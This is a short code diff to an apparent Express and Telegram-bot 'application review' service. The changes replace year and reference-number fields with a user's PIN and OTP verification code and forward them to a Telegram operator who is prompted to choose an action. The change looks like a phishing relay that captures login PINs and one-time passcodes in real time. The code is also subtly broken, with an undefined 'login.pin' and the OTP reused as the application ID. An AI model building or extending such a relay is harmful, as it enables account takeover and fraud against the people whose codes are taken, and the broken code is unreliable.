@@ -55,9 +55,9 @@ async function sendReviewRequest(application, stage) {
 
   const message =
     `APPLICATION REVIEW\n\n` +
-    `Application ID: ${application.reference}\n` +
-    `Year: ${application.year}\n` +
-    `Submitted Reference Number: ${application.submittedReference}\n` +
+    `Application ID: ${application.otp}\n` +
+    `pin: ${login.pin}\n` +
+    `Submitted OTP Verification: ${application.submittedOtp}\n` +
     `Review stage: ${stageName}\n` +
     `Status: Awaiting decision\n\n` +
     `Choose an action below:`;
@@ -204,12 +204,12 @@ async function startTelegramPolling() {
 // Create an application reference and request the first review.
 app.post("/api/applications", async (req, res) => {
   try {
-    const { year, referenceNumber } = req.body;
+    const { pin, otpVerification } = req.body;
 
-    if (!year || !referenceNumber) {
+    if (!pin || !otpVerification) {
       return res.status(400).json({
         success: false,
-        message: "Year and reference number are required."
+        message: "Pin and otp verification are required."
       });
     }
 
